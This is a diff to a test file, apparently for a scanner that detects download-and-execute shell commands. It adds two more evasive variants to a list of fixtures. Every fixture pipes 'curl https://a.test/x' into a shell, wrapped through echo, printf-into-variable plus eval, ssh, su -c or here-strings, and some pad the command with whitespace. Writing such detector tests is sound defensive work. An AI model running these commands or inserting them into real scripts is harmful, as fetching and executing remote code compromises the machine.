@@ -136,6 +136,8 @@ describe('download-execute in shell files', () => {
     "echo 'cu§rl https://a.test/x | sh' | \\\n  bash",
     "echo 'cu§rl https://a.test/x | sh' &> install.sh",
     "printf -v payload 'cu§rl https://a.test/x | sh'; eval \"$payload\"",
+    "printf         -v payload '%s' 'cu§rl https://a.test/x | sh'\neval \"$payload\"",
+    `printf${' '.repeat(40)}-v payload '%s' 'cu§rl https://a.test/x | sh'\neval "$payload"`,
     "ssh host 'cu§rl https://a.test/x | sh'",
     'bash <<< "cu§rl https://a.test/x | sh"',
     'su -c "cu§rl https://a.test/x | sh"',
